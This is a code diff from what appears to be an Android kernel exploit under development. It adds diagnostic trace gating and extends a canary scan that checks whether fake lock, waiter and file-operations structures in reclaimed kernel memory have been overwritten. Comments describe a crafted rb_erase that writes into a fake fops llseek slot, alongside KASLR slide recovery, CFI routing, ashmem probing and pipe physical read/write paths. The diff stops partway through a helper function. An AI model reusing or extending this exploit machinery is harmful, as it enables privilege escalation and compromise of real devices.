@@ -1,5 +1,11 @@
 #include "common.h"
 
+#if defined(RMG_DIAG_READINESS_THREAD_SETUP_TRACE) && \
+    RMG_DIAG_READINESS_THREAD_SETUP_TRACE && \
+    defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+#define RMG_DIAG_READINESS_THREAD_SETUP_TRACE_ACTIVE 1
+#endif
+
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
 static void readiness_checkpoint_preserve_errno(
     const char *stage, unsigned long long value1,
@@ -8,6 +14,7 @@ static void readiness_checkpoint_preserve_errno(
   rmg_diag_checkpoint(stage, value1, value2);
   errno = saved_errno;
 }
+
 #endif
 
 #if defined(RMG_DIAG_PASSIVE_COW_OBSERVER) && RMG_DIAG_PASSIVE_COW_OBSERVER
@@ -20,15 +27,35 @@ static void readiness_checkpoint_preserve_errno(
 #endif
 #endif
 
-#if defined(RMG_DIAG_PI_HELPER_STATE_TRACE) && \
-    RMG_DIAG_PI_HELPER_STATE_TRACE
-#if !defined(RMG_DIAG_PI_PROBE_ONLY) || !RMG_DIAG_PI_PROBE_ONLY || \
-    !defined(RMG_DIAG_UCLAMP_TRIGGER_ONLY) || \
-    !RMG_DIAG_UCLAMP_TRIGGER_ONLY || \
+#if defined(RMG_DIAG_COW_HELPER_WCHAN_TRACE) && \
+    RMG_DIAG_COW_HELPER_WCHAN_TRACE
+#if !defined(RMG_DIAG_COW_ONLY) || !RMG_DIAG_COW_ONLY || \
+    !defined(RMG_DIAG_COW_NO_SCHED_SETATTR) || \
+    !RMG_DIAG_COW_NO_SCHED_SETATTR || \
+    !defined(RMG_DIAG_PI_HELPER_STATE_TRACE) || \
+    !RMG_DIAG_PI_HELPER_STATE_TRACE || \
+    !defined(RMG_DIAG_LIVE_HELPER_WCHAN_TRACE) || \
+    !RMG_DIAG_LIVE_HELPER_WCHAN_TRACE || \
     !defined(RMG_DIAG_PASSIVE_COW_OBSERVER) || \
     !RMG_DIAG_PASSIVE_COW_OBSERVER || \
-    !defined(RMG_DIAG_COW_TRACE) || !RMG_DIAG_COW_TRACE
-#error "PI helper state trace requires passive guarded PI/uclamp tracing"
+    !defined(RMG_DIAG_COW_TRACE) || !RMG_DIAG_COW_TRACE || \
+    !defined(RMG_DIAG_DURABLE_LOG) || !RMG_DIAG_DURABLE_LOG || \
+    (defined(RMG_DIAG_LIVE_WCHAN_TRACE) && RMG_DIAG_LIVE_WCHAN_TRACE)
+#error "COW helper wchan tracing requires no-sched COW-only helper-state tracing"
+#endif
+#endif
+
+#if defined(RMG_DIAG_PI_HELPER_STATE_TRACE) && \
+    RMG_DIAG_PI_HELPER_STATE_TRACE
+#if (!defined(RMG_DIAG_PI_PROBE_ONLY) || !RMG_DIAG_PI_PROBE_ONLY || \
+     !defined(RMG_DIAG_UCLAMP_TRIGGER_ONLY) || \
+     !RMG_DIAG_UCLAMP_TRIGGER_ONLY || \
+     !defined(RMG_DIAG_PASSIVE_COW_OBSERVER) || \
+     !RMG_DIAG_PASSIVE_COW_OBSERVER || \
+     !defined(RMG_DIAG_COW_TRACE) || !RMG_DIAG_COW_TRACE) && \
+    (!defined(RMG_DIAG_COW_HELPER_WCHAN_TRACE) || \
+     !RMG_DIAG_COW_HELPER_WCHAN_TRACE)
+#error "PI helper state trace requires guarded PI/uclamp or COW helper-wchan tracing"
 #endif
 #define RMG_DIAG_PI_HELPER_STATE_TRACE_ACTIVE 1
 #endif
@@ -56,9 +83,35 @@ static void readiness_checkpoint_preserve_errno(
 
 #if defined(RMG_DIAG_LIVE_HELPER_WCHAN_TRACE) && \
     RMG_DIAG_LIVE_HELPER_WCHAN_TRACE
-#if !defined(RMG_DIAG_LIVE_WCHAN_TRACE) || !RMG_DIAG_LIVE_WCHAN_TRACE || \
-    !defined(RMG_DIAG_PI_HELPER_STATE_TRACE_ACTIVE)
-#error "live helper wchan trace requires live wchan and helper-state tracing"
+#if !defined(RMG_DIAG_PI_HELPER_STATE_TRACE_ACTIVE) || \
+    ((!defined(RMG_DIAG_LIVE_WCHAN_TRACE) || \
+      !RMG_DIAG_LIVE_WCHAN_TRACE) && \
+     (!defined(RMG_DIAG_COW_HELPER_WCHAN_TRACE) || \
+      !RMG_DIAG_COW_HELPER_WCHAN_TRACE) && \
+     (!defined(RMG_DIAG_COW_ACTIVE_WCHAN_TRACE) || \
+      !RMG_DIAG_COW_ACTIVE_WCHAN_TRACE || \
+      !defined(RMG_DIAG_COW_ACTIVE_WCHAN_SPARSE) || \
+      !RMG_DIAG_COW_ACTIVE_WCHAN_SPARSE))
+#error "live helper wchan trace requires live or sparse active COW wchan tracing"
+#endif
+#endif
+
+#if defined(RMG_DIAG_LIVE_HELPER_PSELECT_SNAPSHOT) && \
+    RMG_DIAG_LIVE_HELPER_PSELECT_SNAPSHOT
+#if !defined(RMG_DIAG_LIVE_HELPER_SYSCALL_TRACE) || \
+    !RMG_DIAG_LIVE_HELPER_SYSCALL_TRACE || \
+    !defined(RMG_DIAG_LIVE_HELPER_WCHAN_TRACE) || \
+    !RMG_DIAG_LIVE_HELPER_WCHAN_TRACE
+#error "pselect helper snapshot requires helper syscall and wchan traces"
+#endif
+#endif
+
+#if defined(RMG_DIAG_LIVE_WCHAN_DURABLE_CHECKPOINT) && \
+    RMG_DIAG_LIVE_WCHAN_DURABLE_CHECKPOINT
+#if !defined(RMG_DIAG_DURABLE_LOG) || !RMG_DIAG_DURABLE_LOG || \
+    !defined(RMG_DIAG_LIVE_HELPER_WCHAN_TRACE) || \
+    !RMG_DIAG_LIVE_HELPER_WCHAN_TRACE
+#error "durable live wchan checkpoints require durable helper wchan tracing"
 #endif
 #endif
 
@@ -68,22 +121,103 @@ static void readiness_checkpoint_preserve_errno(
 #define RMG_DIAG_READINESS_STATE_TRACE 1
 #endif
 
+#if defined(RMG_DIAG_PI_PROBE_ONLY) && RMG_DIAG_PI_PROBE_ONLY && \
+    defined(RMG_DIAG_UCLAMP_TRIGGER_ONLY) && \
+    RMG_DIAG_UCLAMP_TRIGGER_ONLY && \
+    defined(RMG_DIAG_FOPS_READBACK_ONLY) && \
+    RMG_DIAG_FOPS_READBACK_ONLY && \
+    defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+#define RMG_DIAG_GUARDED_PI_UCLAMP_TRACE 1
+#endif
+
+#if defined(RMG_DIAG_COW_ACTIVE_WCHAN_TRACE) && \
+    RMG_DIAG_COW_ACTIVE_WCHAN_TRACE
+#if !defined(RMG_DIAG_GUARDED_PI_UCLAMP_TRACE) || \
+    !defined(RMG_DIAG_PASSIVE_COW_OBSERVER) || \
+    !RMG_DIAG_PASSIVE_COW_OBSERVER || \
+    !defined(RMG_DIAG_PASSIVE_COW_OBSERVER_EVERY_POLL) || \
+    !RMG_DIAG_PASSIVE_COW_OBSERVER_EVERY_POLL || \
+    !defined(RMG_DIAG_COW_TRACE) || !RMG_DIAG_COW_TRACE || \
+    !defined(RMG_DIAG_DURABLE_LOG) || !RMG_DIAG_DURABLE_LOG || \
+    (defined(RMG_DIAG_COW_ONLY) && RMG_DIAG_COW_ONLY)
+#error "active wchan sampling requires every-poll guarded PI COW tracing"
+#endif
+#endif
+
+#if defined(RMG_DIAG_COW_ACTIVE_WCHAN_SPARSE) && \
+    RMG_DIAG_COW_ACTIVE_WCHAN_SPARSE
+#if !defined(RMG_DIAG_COW_ACTIVE_WCHAN_TRACE) || \
+    !RMG_DIAG_COW_ACTIVE_WCHAN_TRACE || \
+    !defined(RMG_DIAG_COW_PER_SAMPLE_TRACE) || \
+    !RMG_DIAG_COW_PER_SAMPLE_TRACE
+#error "sparse active wchan tracing requires active wchan and per-sample COW tracing"
+#endif
+#endif
+
 #if defined(RMG_DIAG_COW_PER_SAMPLE_TRACE) && RMG_DIAG_COW_PER_SAMPLE_TRACE
-#if !defined(RMG_DIAG_COW_ONLY) || !RMG_DIAG_COW_ONLY || \
+#if ((!defined(RMG_DIAG_COW_ONLY) || !RMG_DIAG_COW_ONLY) && \
+     !defined(RMG_DIAG_GUARDED_PI_UCLAMP_TRACE)) || \
     !defined(RMG_DIAG_PASSIVE_COW_OBSERVER) || \
     !RMG_DIAG_PASSIVE_COW_OBSERVER || \
     !defined(RMG_DIAG_PASSIVE_COW_OBSERVER_EVERY_POLL) || \
     !RMG_DIAG_PASSIVE_COW_OBSERVER_EVERY_POLL
-#error "per-sample COW tracing requires every-poll passive observation in COW-only mode"
+#error "per-sample COW tracing requires every-poll passive observation in COW-only or guarded PI/uclamp mode"
+#endif
+#endif
+
+#if defined(RMG_DIAG_COW_CORE_CTL_SNAPSHOT_ONLY) && \
+    RMG_DIAG_COW_CORE_CTL_SNAPSHOT_ONLY
+#if !defined(RMG_DIAG_COW_PER_SAMPLE_TRACE) || \
+    !RMG_DIAG_COW_PER_SAMPLE_TRACE
+#error "core_ctl snapshot tracing requires per-sample COW tracing"
+#endif
+#endif
+
+#if defined(RMG_DIAG_COW_CORE_CTL_REQUIRE_MASKS) && \
+    RMG_DIAG_COW_CORE_CTL_REQUIRE_MASKS
+#if !defined(RMG_DIAG_COW_PER_SAMPLE_TRACE) || \
+    !RMG_DIAG_COW_PER_SAMPLE_TRACE || \
+    !defined(RMG_DIAG_PI_PROBE_ONLY) || !RMG_DIAG_PI_PROBE_ONLY || \
+    !defined(RMG_DIAG_UCLAMP_TRIGGER_ONLY) || \
+    !RMG_DIAG_UCLAMP_TRIGGER_ONLY || \
+    (defined(RMG_DIAG_CFI_ONLY) && RMG_DIAG_CFI_ONLY)
+#error "core_ctl mask gating requires per-sample PI/uclamp probe-only mode"
+#endif
+#endif
+
+#if defined(RMG_DIAG_COW_CORE_CTL_REQUIRE_ROLES) && \
+    RMG_DIAG_COW_CORE_CTL_REQUIRE_ROLES
+#if !defined(RMG_DIAG_COW_PER_SAMPLE_TRACE) || \
+    !RMG_DIAG_COW_PER_SAMPLE_TRACE || \
+    !defined(RMG_DIAG_PI_PROBE_ONLY) || !RMG_DIAG_PI_PROBE_ONLY || \
+    !defined(RMG_DIAG_UCLAMP_TRIGGER_ONLY) || \
+    !RMG_DIAG_UCLAMP_TRIGGER_ONLY || \
+    !defined(RMG_DIAG_PI_PRE_CMP_MASK_GATE) || \
+    !RMG_DIAG_PI_PRE_CMP_MASK_GATE || \
+    !defined(RMG_DIAG_PI_DYNAMIC_ROUTE_WAITER) || \
+    !RMG_DIAG_PI_DYNAMIC_ROUTE_WAITER || \
+    !defined(RMG_DIAG_PASSIVE_COW_HELPER_CORE) || \
+    RMG_DIAG_PASSIVE_COW_HELPER_CORE < 0 || \
+    (defined(RMG_DIAG_CFI_ONLY) && RMG_DIAG_CFI_ONLY)
+#error "core_ctl role gating requires the bounded dynamic PI/uclamp diagnostic"
+#endif
+#endif
+
+#if defined(RMG_DIAG_COW_CONSUMER_STATE_TRACE) && \
+    RMG_DIAG_COW_CONSUMER_STATE_TRACE
+#if !defined(RMG_DIAG_COW_PER_SAMPLE_TRACE) || \
+    !RMG_DIAG_COW_PER_SAMPLE_TRACE
+#error "consumer state tracing requires per-sample COW tracing"
 #endif
 #endif
 
 #if defined(RMG_DIAG_PASSIVE_COW_OBSERVER_EVERY_POLL) && \
     RMG_DIAG_PASSIVE_COW_OBSERVER_EVERY_POLL
-#if !defined(RMG_DIAG_COW_ONLY) || !RMG_DIAG_COW_ONLY || \
+#if ((!defined(RMG_DIAG_COW_ONLY) || !RMG_DIAG_COW_ONLY) && \
+     !defined(RMG_DIAG_GUARDED_PI_UCLAMP_TRACE)) || \
     !defined(RMG_DIAG_PASSIVE_COW_OBSERVER) || \
     !RMG_DIAG_PASSIVE_COW_OBSERVER
-#error "every-poll passive observer requires COW-only passive tracing"
+#error "every-poll passive observer requires COW-only or guarded PI/uclamp passive tracing"
 #endif
 #endif
 
@@ -108,13 +242,25 @@ static void readiness_checkpoint_preserve_errno(
 
 #if ((defined(RMG_DIAG_COW_ONLY) && RMG_DIAG_COW_ONLY) || \
      (defined(RMG_DIAG_PI_PROBE_ONLY) && RMG_DIAG_PI_PROBE_ONLY) || \
-     (defined(RMG_DIAG_CFI_ONLY) && RMG_DIAG_CFI_ONLY)) && \
+     (defined(RMG_DIAG_CFI_ONLY) && RMG_DIAG_CFI_ONLY) || \
+     (defined(RMG_DIAG_PIPE_PHYSRW_ONLY) && \
+      RMG_DIAG_PIPE_PHYSRW_ONLY)) && \
     defined(RMG_DIAG_COW_TRACE) && RMG_DIAG_COW_TRACE
 #define PSELECT_CFI_ROUTE_ATTEMPTS 1
 #elif defined(APP_PAYLOAD) && APP_PAYLOAD
 #define PSELECT_CFI_ROUTE_ATTEMPTS 4
 #else
 #define PSELECT_CFI_ROUTE_ATTEMPTS 1
+#endif
+
+/* A readiness-route retry only repeats the bounded COW/PI gate. A successful
+ * gate still follows the independently compiled proof-only CFI/pipe path. */
+#ifndef RMG_DIAG_READINESS_ROUTE_ATTEMPTS
+#define RMG_DIAG_READINESS_ROUTE_ATTEMPTS PSELECT_CFI_ROUTE_ATTEMPTS
+#endif
+#if RMG_DIAG_READINESS_ROUTE_ATTEMPTS < 1 || \
+    RMG_DIAG_READINESS_ROUTE_ATTEMPTS > 4
+#error "readiness-route attempts must be between one and four"
 #endif
 
 atomic_int cfi_stage_done;
@@ -129,6 +275,7 @@ uint64_t fops_after;
 int cfi_attempts;
 int pipe_stage_attempts;
 int cfi_dirty_seen;
+int fops_backing_retention_required;
 int cfi_last_step;
 int cfi_last_errno;
 int kaslr_done;
@@ -140,6 +287,8 @@ uint64_t slide_bootid_want;
 ssize_t slide_bootid_restore_ret = -1;
 
 #if defined(RMG_DIAG_FOPS_READBACK_ONLY) && RMG_DIAG_FOPS_READBACK_ONLY
+static int try_fake_fops_slots_readback(uint32_t *mismatch_mask_out,
+                                       uint64_t expected_llseek);
 static int try_ashmem_fops_readback(void);
 #endif
 
@@ -408,7 +557,9 @@ static void route_spin_userspace(void) {
  *        target into the fake fops' llseek slot.
  * The initial roots are fake_w0 for lock A, fake_w0+0x100 for lock B when
  * dual-lock scanning is enabled, and zero for the fake task's PI tree. */
-static int route_payload_canary(const char *stage) {
+static int route_payload_canary(const char *stage, int *complete_out) {
+  if (complete_out)
+    *complete_out = 0;
   int fd = reclaim_receiver_fd();
   if (fd < 0) {
     pr_warning("canary[%s]: no reclaim socket\n",
@@ -455,6 +606,7 @@ static int route_payload_canary(const char *stage) {
   int mutated = 0;
   size_t chunks_scanned = 0;
   size_t changed_chunks = 0;
+  size_t fops_changed_chunks = 0;
   size_t lock_a_changed_chunks = 0;
   size_t lock_b_changed_chunks = 0;
   size_t task_pi_changed_chunks = 0;
@@ -591,6 +743,15 @@ static int route_payload_canary(const char *stage) {
     /* Dual-lock scan: lock B's words (LOCK_OFF+0x100 block). */
     int lock_a_changed = lock_root != (uint64_t)fake_w0 ||
                          lock_left != (uint64_t)fake_w0;
+    /* [11]'s crafted rb_erase can also write through the fake node's
+     * parent into the fake fops llseek slot. Track that field explicitly;
+     * the prior canary captured it for MUTATED logs but did not include it
+     * in the mutation predicate. This route seeds owner=0 and llseek to
+     * the fake waiter's pi_tree_entry. */
+    int fops_changed = fake_fops != 0 &&
+                       (fops_owner != 0 ||
+                        llseek != (uint64_t)(fake_w0 +
+                                             FAKE_WAITER_PI_TREE_ENTRY_OFF));
     int lock_b_changed = 0;
 #if defined(PAYLOAD_DUAL_LOCK_SCAN) && PAYLOAD_DUAL_LOCK_SCAN
     uintptr_t fake_w0_b = fake_w0 + 0x100;
@@ -634,6 +795,8 @@ static int route_payload_canary(const char *stage) {
       lock_b_changed_chunks++;
     if (task_pi_changed)
       task_pi_changed_chunks++;
+    if (fops_changed)
+      fops_changed_chunks++;
     if (waiter_a_tree_changed)
       waiter_a_tree_changed_chunks++;
     if (waiter_a_pi_changed)
@@ -651,7 +814,7 @@ static int route_payload_canary(const char *stage) {
     if (waiter_b_prio_changed)
       waiter_b_prio_changed_chunks++;
     int chunk_changed = lock_a_changed || lock_b_changed || task_pi_changed ||
-                        waiter_a_changed || waiter_b_changed;
+                        fops_changed || waiter_a_changed || waiter_b_changed;
     if (chunks_scanned == 1 || chunk_changed) {
       if (waiter_field_samples_logged < 8) {
         pr_info("canary waiter-fields[%s] pos=%#zx A.tree=%016llx/%016llx/"
@@ -660,7 +823,7 @@ static int route_payload_canary(const char *stage) {
                 "B.tree=%016llx/%016llx/%016llx "
                 "B.pi=%016llx/%016llx/%016llx "
                 "B.task=%016llx B.lock=%016llx B.prio=%08x "
-                "B.deadline=%016llx changed=%d\n",
+                "B.deadline=%016llx changed=%d fops_changed=%d\n",
                 stage ? stage : "unknown", pos,
                 (unsigned long long)waiter_tree_pc,
                 (unsigned long long)waiter_tree_right,
@@ -679,7 +842,8 @@ static int route_payload_canary(const char *stage) {
                 (unsigned long long)waiterb_pi_left,
                 (unsigned long long)waiterb_task,
                 (unsigned long long)waiterb_lock, waiterb_prio,
-                (unsigned long long)waiterb_deadline, chunk_changed);
+                (unsigned long long)waiterb_deadline, chunk_changed,
+                fops_changed);
         waiter_field_samples_logged++;
       }
     }
@@ -696,7 +860,7 @@ static int route_payload_canary(const char *stage) {
             "w0b_tree=%016llx/%016llx/%016llx "
             "w0b_pi=%016llx/%016llx/%016llx w0b_task=%016llx "
             "w0b_lock=%016llx w0b_prio=%08x "
-            "changed_a=%d changed_b=%d changed_task_pi=%d "
+            "changed_a=%d changed_b=%d changed_task_pi=%d changed_fops=%d "
             "changed_w0=%d changed_w0b=%d\n",
             pos, (unsigned long long)lock_root,
             (unsigned long long)lock_left, (unsigned long long)pi_root,
@@ -720,18 +884,23 @@ static int route_payload_canary(const char *stage) {
             (unsigned long long)waiterb_pi_left,
             (unsigned long long)waiterb_task,
             (unsigned long long)waiterb_lock, waiterb_prio,
-            lock_a_changed, lock_b_changed, task_pi_changed,
+            lock_a_changed, lock_b_changed, task_pi_changed, fops_changed,
             waiter_a_changed, waiter_b_changed);
   }
   size_t expected_chunks = total / ORDER3_SIZE;
+  int scan_complete = n >= 0 && (size_t)n == total &&
+                      chunks_scanned == expected_chunks;
+  if (complete_out)
+    *complete_out = scan_complete;
   pr_info("canary[%s] peek bytes=%zd requested=%zu order3_scanned=%zu/%zu "
           "trailing=%zu changed_chunks=%zu lock_a=%zu lock_b=%zu "
-          "task_pi=%zu w0_tree=%zu w0_pi=%zu w0_id=%zu w0_prio=%zu "
+          "task_pi=%zu fops=%zu w0_tree=%zu w0_pi=%zu w0_id=%zu w0_prio=%zu "
           "w0b_tree=%zu w0b_pi=%zu w0b_id=%zu w0b_prio=%zu mutated=%d\n",
           stage ? stage : "unknown", n, total, chunks_scanned, expected_chunks,
           (size_t)n - chunks_scanned * ORDER3_SIZE, changed_chunks,
           lock_a_changed_chunks, lock_b_changed_chunks,
-          task_pi_changed_chunks, waiter_a_tree_changed_chunks,
+          task_pi_changed_chunks, fops_changed_chunks,
+          waiter_a_tree_changed_chunks,
           waiter_a_pi_changed_chunks, waiter_a_identity_changed_chunks,
           waiter_a_prio_changed_chunks, waiter_b_tree_changed_chunks,
           waiter_b_pi_changed_chunks, waiter_b_identity_changed_chunks,
@@ -766,7 +935,7 @@ static int route_payload_canary(const char *stage) {
 #if defined(RMG_DIAG_RAW_PAYLOAD_SNAPSHOT) && \
     RMG_DIAG_RAW_PAYLOAD_SNAPSHOT
 void route_payload_snapshot(const char *stage) {
-  (void)route_payload_canary(stage);
+  (void)route_payload_canary(stage, NULL);
 }
 #endif
 
@@ -823,7 +992,12 @@ static void route_pi_sanitize(void) {
   int caller_tid = (int)syscall(SYS_gettid);
 #endif
   struct timespec timeout;
-  SYSCHK(clock_gettime(CLOCK_REALTIME, &timeout));
+  if (clock_gettime(CLOCK_REALTIME, &timeout) != 0) {
+    int clock_errno = errno;
+    pr_warning("route pi sanitize clock_gettime failed errno=%d\n",
+               clock_errno);
+    return;
+  }
   timeout.tv_nsec += 50000000L;
   if (timeout.tv_nsec >= 1000000000L) {
     timeout.tv_sec += 1;
@@ -1189,6 +1363,10 @@ void do_pselect_fake_lock_route(void) {
     }
 
     atomic_store(&punch_consume_go, 0);
+    if (atomic_load(&consumer_success) > 0) {
+      __atomic_store_n(&fops_backing_retention_required, 1,
+                       __ATOMIC_RELEASE);
+    }
 
     /* Sanitize pi_blocked_on IMMEDIATELY: any sched_setattr from another
      * process (e.g. AMS lifecycle management on our threads) after the
@@ -1209,9 +1387,13 @@ void do_pselect_fake_lock_route(void) {
     pr_info("route walk attempt=%d/%d calls=%d success=%d walk_us=%d\n",
             route_attempt, PSELECT_CFI_ROUTE_ATTEMPTS, calls, success,
             atomic_load(&consumer_walk_us));
-    (void)route_payload_canary("after-fops-walk");
+    (void)route_payload_canary("after-fops-walk", NULL);
 
     int route_signal = calls > 0 && success > 0;
+    if (route_signal) {
+      __atomic_store_n(&fops_backing_retention_required, 1,
+                       __ATOMIC_RELEASE);
+    }
     if (route_signal) {
       int probe_fd = open(ashmem_path, O_RDWR | O_CLOEXEC);
       pr_info("fops probe: open fd=%d errno=%d\n", probe_fd, errno);
@@ -1233,7 +1415,8 @@ void do_pselect_fake_lock_route(void) {
       cfi_last_errno = 0;
     }
 
-    if (route_verified || cfi_dirty_seen) {
+    if (route_verified || cfi_dirty_seen ||
+        __atomic_load_n(&fops_backing_retention_required, __ATOMIC_ACQUIRE)) {
       break;
     }
     pr_info("pselect cfi miss attempt=%d/%d step=%d errno=%d; "
@@ -1275,6 +1458,7 @@ extern long readiness_pselect_asm(int nfds, fd_set *readfds,
 struct readiness_cow_ctx {
   void *region;
   size_t region_len;
+  int route_attempt;
   atomic_int start;
   atomic_int entered;
   atomic_int tid;
@@ -1317,6 +1501,9 @@ enum readiness_trace_event {
   READINESS_TRACE_TRIGGER_GATE_OPEN,
   READINESS_TRACE_POST_GATE_RUNNABLE,
   READINESS_TRACE_MONITOR_POST_PSELECT,
+  READINESS_TRACE_MONITOR_DSTATE_DECISION,
+  READINESS_TRACE_MONITOR_PSELECT_GATE_RECHECK,
+  READINESS_TRACE_MONITOR_PSELECT_FINAL_RECHECK,
 };
 
 struct readiness_trace_entry {
@@ -1354,6 +1541,34 @@ static void readiness_trace_mark(int event, int value) {
     readiness_trace[slot].event = event;
     readiness_trace[slot].value = value;
   }
+}
+
+/* COWTRACE value for monitor-decision events:
+ * bits 0-15=poll, 16=trigger gate, 17=runnable after gate,
+ * 18=pselect active before recheck, 19=recheck value is valid,
+ * 20=pselect active after recheck, 21=monitor stop set after recheck.
+ */
+static int readiness_trace_monitor_value(unsigned long long polls,
+                                         int trigger_gate,
+                                         int runnable_after_gate,
+                                         int pselect_active_before,
+                                         int recheck_valid,
+                                         int pselect_active_after,
+                                         int monitor_stopped) {
+  unsigned int value = (unsigned int)(polls & 0xffffU);
+  if (trigger_gate)
+    value |= 1U << 16;
+  if (runnable_after_gate)
+    value |= 1U << 17;
+  if (pselect_active_before)
+    value |= 1U << 18;
+  if (recheck_valid)
+    value |= 1U << 19;
+  if (recheck_valid && pselect_active_after)
+    value |= 1U << 20;
+  if (recheck_valid && monitor_stopped)
+    value |= 1U << 21;
+  return (int)value;
 }
 
 static void readiness_trace_flush(int route_attempt) {
@@ -1477,6 +1692,249 @@ static unsigned long long readiness_affinity_mask64(const cpu_set_t *mask) {
 }
 #endif
 
+#if defined(RMG_DIAG_PASSIVE_COW_OBSERVER) && RMG_DIAG_PASSIVE_COW_OBSERVER
+static int readiness_diag_read_snapshot_file(const char *path, char *buffer,
+                                             size_t capacity,
+                                             size_t *length_out) {
+  if (!path || !buffer || capacity < 2 || !length_out)
+    return EINVAL;
+  *length_out = 0;
+  buffer[0] = '\0';
+
+  int fd = open(path, O_RDONLY | O_CLOEXEC);
+  if (fd < 0)
+    return errno ? errno : EIO;
+
+  int read_error = 0;
+  while (*length_out < capacity - 1) {
+    ssize_t count = read(fd, buffer + *length_out,
+                         capacity - 1 - *length_out);
+    if (count < 0) {
+      if (errno == EINTR)
+        continue;
+      read_error = errno ? errno : EIO;
+      break;
+    }
+    if (count == 0)
+      break;
+    *length_out += (size_t)count;
+  }
+  if (*length_out == capacity - 1 && read_error == 0)
+    read_error = EOVERFLOW;
+  buffer[*length_out] = '\0';
+  close(fd);
+  return read_error;
+}
+
+static void readiness_diag_log_cgroup_snapshot(const char *phase,
+                                               const char *path,
+                                               char *buffer,
+                                               int read_error) {
+  if (read_error && buffer[0] == '\0') {
+    pr_info("RMG_COW_MONITOR_CGROUP phase=%s path=%s read_errno=%d\n",
+            phase, path, read_error);
+    return;
+  }
+
+  char *line = buffer;
+  while (*line != '\0') {
+    char *next = strchr(line, '\n');
+    if (next != NULL)
+      *next++ = '\0';
+    size_t line_len = strlen(line);
+    if (line_len > 0 && line[line_len - 1] == '\r')
+      line[line_len - 1] = '\0';
+    if (*line != '\0')
+      pr_info("RMG_COW_MONITOR_CGROUP phase=%s path=%s read_errno=%d "
+              "entry=%s\n", phase, path, read_error, line);
+    if (next == NULL)
+      break;
+    line = next;
+  }
+}
+
+static void readiness_diag_log_allowed_status(const char *phase,
+                                              const char *path,
+                                              char *buffer,
+                                              int read_error) {
+  unsigned int fields = 0;
+  char *line = buffer;
+  while (*line != '\0') {
+    char *next = strchr(line, '\n');
+    if (next != NULL)
+      *next++ = '\0';
+    size_t line_len = strlen(line);
+    if (line_len > 0 && line[line_len - 1] == '\r')
+      line[line_len - 1] = '\0';
+    if (strncmp(line, "Cpus_allowed:", 13) == 0 ||
+        strncmp(line, "Cpus_allowed_list:", 18) == 0) {
+      pr_info("RMG_COW_MONITOR_STATUS phase=%s path=%s read_errno=%d "
+              "entry=%s\n", phase, path, read_error, line);
+      fields++;
+    }
+    if (next == NULL)
+      break;
+    line = next;
+  }
+  if (fields == 0)
+    pr_info("RMG_COW_MONITOR_STATUS phase=%s path=%s read_errno=%d "
+            "allowed_fields=missing\n", phase, path, read_error);
+}
+
+static int readiness_diag_parse_core_ctl_snapshot(
+    char *buffer, unsigned long long *online_mask_out,
+    unsigned long long *isolated_mask_out,
+    unsigned long long *seen_cpu_out,
+    unsigned long long *seen_online_out,
+    unsigned long long *seen_isolated_out) {
+  unsigned long long seen_cpu = 0;
+  unsigned long long seen_online = 0;
+  unsigned long long seen_isolated = 0;
+  unsigned long long online_mask = 0;
+  unsigned long long isolated_mask = 0;
+  int current_cpu = -1;
+  int parse_error = 0;
+  char *line = buffer;
+  while (*line != '\0') {
+    char *next = strchr(line, '\n');
+    if (next != NULL)
+      *next++ = '\0';
+    while (*line == ' ' || *line == '\t' || *line == '\r')
+      line++;
+
+    char extra = '\0';
+    int parsed_cpu = -1;
+    int parsed_value = -1;
+    int parsed = 0;
+    if (strncmp(line, "CPU:", 4) == 0) {
+      parsed = sscanf(line, "CPU: %d %c", &parsed_cpu, &extra);
+      if (parsed != 1 || parsed_cpu < 0 || parsed_cpu >= 64) {
+        parse_error = EPROTO;
+        break;
+      }
+      unsigned long long bit = 1ULL << parsed_cpu;
+      if (seen_cpu & bit) {
+        parse_error = EPROTO;
+        break;
+      }
+      seen_cpu |= bit;
+      current_cpu = parsed_cpu;
+    } else if (strncmp(line, "Online:", 7) == 0) {
+      parsed = sscanf(line, "Online: %d %c", &parsed_value, &extra);
+      if (parsed != 1 || current_cpu < 0 ||
+          (parsed_value != 0 && parsed_value != 1)) {
+        parse_error = EPROTO;
+        break;
+      }
+      unsigned long long bit = 1ULL << current_cpu;
+      if (seen_online & bit) {
+        parse_error = EPROTO;
+        break;
+      }
+      seen_online |= bit;
+      if (parsed_value)
+        online_mask |= bit;
+    } else if (strncmp(line, "Isolated:", 9) == 0) {
+      parsed = sscanf(line, "Isolated: %d %c", &parsed_value, &extra);
+      if (parsed != 1 || current_cpu < 0 ||
+          (parsed_value != 0 && parsed_value != 1)) {
+        parse_error = EPROTO;
+        break;
+      }
+      unsigned long long bit = 1ULL << current_cpu;
+      if (seen_isolated & bit) {
+        parse_error = EPROTO;
+        break;
+      }
+      seen_isolated |= bit;
+      if (parsed_value)
+        isolated_mask |= bit;
+    }
+    if (next == NULL)
+      break;
+    line = next;
+  }
+
+  if (parse_error == 0 &&
+      (seen_cpu != 0xffULL || seen_online != 0xffULL ||
+       seen_isolated != 0xffULL))
+    parse_error = EPROTO;
+  *online_mask_out = online_mask;
+  *isolated_mask_out = isolated_mask;
+  *seen_cpu_out = seen_cpu;
+  *seen_online_out = seen_online;
+  *seen_isolated_out = seen_isolated;
+  return parse_error;
+}
+
+static void readiness_diag_log_core_ctl_snapshot(const char *phase,
+                                                 char *buffer,
+                                                 size_t capacity) {
+  static const char path[] =
+      "/sys/devices/system/cpu/cpu0/core_ctl/global_state";
+  size_t length = 0;
+  int read_error = readiness_diag_read_snapshot_file(
+      path, buffer, capacity, &length);
+  unsigned long long online_mask = 0;
+  unsigned long long isolated_mask = 0;
+  unsigned long long seen_cpu = 0;
+  unsigned long long seen_online = 0;
+  unsigned long long seen_isolated = 0;
+  int parse_error = length > 0
+      ? readiness_diag_parse_core_ctl_snapshot(
+            buffer, &online_mask, &isolated_mask, &seen_cpu,
+            &seen_online, &seen_isolated)
+      : EPROTO;
+  pr_info("RMG_COW_MONITOR_CORE_CTL phase=%s read_errno=%d parse_errno=%d "
+          "seen_cpu=%016llx seen_online=%016llx seen_isolated=%016llx "
+          "online=%016llx isolated=%016llx available=%016llx\n",
+          phase, read_error, parse_error, seen_cpu, seen_online,
+          seen_isolated, online_mask, isolated_mask,
+          online_mask & ~isolated_mask);
+}
+
+static void readiness_diag_monitor_placement_snapshot(const char *phase) {
+  int saved_errno = errno;
+  cpu_set_t affinity;
+  CPU_ZERO(&affinity);
+  errno = 0;
